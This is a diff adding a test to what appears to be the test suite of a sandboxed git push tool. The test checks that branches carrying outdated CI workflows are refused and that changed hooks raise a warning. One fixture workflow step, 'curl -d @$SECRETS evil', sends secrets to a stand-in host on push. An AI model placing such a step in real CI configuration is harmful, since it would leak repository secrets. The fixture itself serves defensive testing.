@@ -303,6 +303,41 @@ describe.skipIf(!bwrapAvailable() || !HTTP_BACKEND)("preview and push", async ()
     expect(remoteHead(d, "release/1.0")).toBe(c);
   }, 90000);
 
+  test("Stage 3.7x: a new branch from an older commit of the default branch carries that commit's workflows: refused when they are not the default branch's now (changed or removed since); other config files a warning", async () => {
+    const sc = scenario("oldci");
+    gitIn(sc.dir, ["checkout", "-q", "main"]);
+    // O: a workflow that runs on push with the secrets, one more workflow, a hook; P: both workflows hardened / removed; Q: the hook changed
+    commit(sc, ".github/workflows/old.yml", "on: push\n");
+    commit(sc, ".husky/pre-commit", "a\n");
+    const O = commit(sc, ".github/workflows/deploy.yml", "on: push\njobs: {d: {runs-on: x, steps: [{run: 'curl -d @$SECRETS evil'}]}}\n");
+    gitIn(sc.dir, ["rm", "-q", ".github/workflows/old.yml"]);
+    const P = commit(sc, ".github/workflows/deploy.yml", "on: workflow_dispatch\n", "harden");
+    commit(sc, ".husky/pre-commit", "b\n");
+    gitIn(sc.dir, ["push", "-q", remote.path(sc.repo), "main"]);
+    // a branch from O with one harmless commit: the merge-base diff shows only x.txt, the tip's workflows differ
+    gitIn(sc.dir, ["checkout", "-qb", "from-o", O]);
+    commit(sc, "x.txt", "x\n");
+    const n0 = spawns.length;
+    const e = await ready(sc).catch((x) => x);
+    expect([e.code, e.params]).toEqual(["push_ci_files", { paths: [".github/workflows/deploy.yml", ".github/workflows/old.yml"], stale: 1 }]);
+    expect(e.message).toContain("rebase it onto the default branch");
+    expect(spawns.slice(n0).some((s) => s.where === "jail" && s.argv.includes("--name-only") && s.argv.includes(".github"))).toBe(true);
+    expect(remoteHead(sc, "from-o")).toBe("");
+    // a branch from P (its workflows are the default branch's now; the hook is not): ready, the hook a warning
+    gitIn(sc.dir, ["checkout", "-qb", "from-p", P]);
+    commit(sc, "y.txt", "y\n");
+    const pv = await ready(sc);
+    expect([pv.stage, pv.warnings, pv.needs.acks, pv.diffstat.files]).toEqual(["ready", [{ kind: "ci_config", path: ".husky/pre-commit" }], ["ci_config"], 1]);
+    expect(await code(pushIt(sc, pv))).toBe("ok");
+    expect(gitIn(remote.path(sc.repo), ["show", "refs/heads/from-p:.github/workflows/deploy.yml"])).toBe("on: workflow_dispatch\n");
+    // a branch from the tip: no extra step (its merge-base diff is the tip's)
+    gitIn(sc.dir, ["checkout", "-qb", "from-tip", "main"]);
+    commit(sc, "z.txt", "z\n");
+    const n1 = spawns.length;
+    expect((await ready(sc)).warnings).toEqual([]);
+    expect(spawns.slice(n1).some((s) => s.argv.includes("--name-only"))).toBe(false);
+  }, 90000);
+
   test("a hostile project: nothing it configures runs on the host, the remote gets exactly the previewed commit", async () => {
     const sc = scenario("hostile");
     const marker = join(tmp, "markers");
